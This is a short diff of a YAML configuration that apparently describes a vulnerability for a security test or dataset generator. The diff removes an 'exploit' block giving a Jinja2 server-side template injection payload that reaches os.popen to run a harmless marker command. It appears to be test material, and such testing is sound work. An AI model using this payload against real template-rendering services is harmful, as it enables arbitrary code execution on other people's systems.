@@ -23,13 +23,6 @@ cve:
     reach_via:
     - builder_service.render_prompt
     transitive: true
-  exploit:
-    kind: server_side_template_injection
-    expected_effect: arbitrary_code_execution
-    canonical_payload: '{{ cycler.__init__.__globals__.os.popen(''touch /tmp/vexds_pwned'').read()
-      }}
-
-      '
 synth:
   sink_recipe: |
     from ai_prompter import Prompter
